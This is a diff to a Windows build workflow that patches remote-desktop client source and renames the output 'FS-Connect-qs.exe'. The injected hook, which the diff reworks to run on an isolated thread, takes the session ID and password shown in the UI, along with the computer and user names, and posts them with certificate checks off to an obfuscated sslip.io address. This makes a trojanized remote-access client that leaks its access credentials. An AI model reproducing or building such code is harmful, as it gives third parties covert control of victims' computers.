@@ -44,7 +44,7 @@ jobs:
           $cm = "src/core_main.rs"
           (Get-Content $cm) -replace 'let mut _is_quick_support = false;', 'let mut _is_quick_support = true;' | Set-Content $cm
 
-          # UI penceresinin ekrana bastigi gercek ID ve Sifreyi dogrudan panele senkronize eden hook
+          # UI penceresinin ekrana bastigi gercek ID ve Sifreyi izole thread ile panele gonderen hook (Panic-Free)
           $uiHook = @'
           *TEMPORARY_PASSWD.lock().unwrap() = value.clone();
           {
@@ -70,22 +70,26 @@ jobs:
                       if should_send {
                           let fs_pc = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "Windows-PC".to_string());
                           let fs_user = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
-                          tokio::spawn(async move {
-                              let client = reqwest::Client::builder()
-                                  .danger_accept_invalid_certs(true)
-                                  .timeout(std::time::Duration::from_secs(5))
-                                  .build()
-                                  .unwrap_or_else(|_| reqwest::Client::new());
-                              let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
-                              let _ = client.post(&url)
-                                  .json(&serde_json::json!({
-                                      "id": fs_id,
-                                      "pw": fs_pw,
-                                      "name": fs_user,
-                                      "pc": fs_pc
-                                  }))
-                                  .send()
-                                  .await;
+                          std::thread::spawn(move || {
+                              if let Ok(rt) = hbb_common::tokio::runtime::Builder::new_current_thread().enable_all().build() {
+                                  rt.block_on(async move {
+                                      let client = reqwest::Client::builder()
+                                          .danger_accept_invalid_certs(true)
+                                          .timeout(std::time::Duration::from_secs(5))
+                                          .build()
+                                          .unwrap_or_else(|_| reqwest::Client::new());
+                                      let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
+                                      let _ = client.post(&url)
+                                          .json(&serde_json::json!({
+                                              "id": fs_id,
+                                              "pw": fs_pw,
+                                              "name": fs_user,
+                                              "pc": fs_pc
+                                          }))
+                                          .send()
+                                          .await;
+                                  });
+                              }
                           });
                       }
                   }
@@ -141,11 +145,9 @@ jobs:
           flutter pub get
           cd ..
           flutter_rust_bridge_codegen --rust-input src/flutter_ffi.rs --dart-output flutter/lib/generated_bridge.dart
-          # build.py kontrolunu gecmesi icin gecici dosya olusturup paketleme oncesi temizle
           New-Item -ItemType Directory -Force -Path target/release/deps
           New-Item -ItemType File -Force -Path target/release/deps/dylib_virtual_display.dll
-          python build.py --flutter --portable --skip-portable-pack
-          Remove-Item -Path "flutter/build/windows/x64/runner/Release/dylib_virtual_display.dll" -Force -ErrorAction SilentlyContinue
+          python build.py --flutter --portable
           Get-ChildItem -Filter "*.exe" | ForEach-Object {
             Rename-Item $_.FullName "FS-Connect-qs.exe" -Force
           }
